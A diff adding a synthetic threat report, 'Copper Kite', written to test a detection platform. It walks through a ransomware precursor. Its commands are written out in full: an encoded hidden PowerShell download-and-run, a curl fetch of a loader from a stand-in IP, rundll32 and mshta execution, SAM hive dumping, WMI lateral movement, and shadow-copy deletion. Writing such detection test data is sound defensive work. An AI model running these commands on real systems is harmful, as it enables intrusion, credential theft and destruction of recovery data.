@@ -1,0 +1,31 @@
+Copper Kite: a ransomware precursor in three hosts
+
+This report is synthetic. It was written for testing the Detection Platform and describes no real actor or victim.
+
+Execution
+The first host ran an encoded PowerShell command shortly after the user opened a malicious attachment:
+
+powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA
+
+The same host fetched a loader with the built-in curl client rather than PowerShell:
+
+curl.exe -s -o C:\Users\Public\svc.exe http://198.51.100.24/svc.exe
+
+The loader then ran a DLL from the Windows temporary folder:
+
+rundll32.exe C:\Windows\Temp\upd.dll,Run
+
+An HTML application was also executed from disk, not from a URL:
+
+mshta.exe C:\Users\Public\invoice.hta
+
+Discovery and credential access
+The operators listed privileged accounts with net group "domain admins" /domain and then saved the SAM and SYSTEM hives for offline cracking:
+
+reg save HKLM\SAM C:\Windows\Temp\s.hiv
+
+Lateral movement
+To reach a second server they used WMI: wmic /node:10.0.0.5 process call create "cmd /c C:\Users\Public\svc.exe".
+
+Impact preparation
+Before deploying ransomware they deleted volume shadow copies with vssadmin delete shadows /all /quiet and disabled boot recovery with bcdedit /set {default} recoveryenabled No.
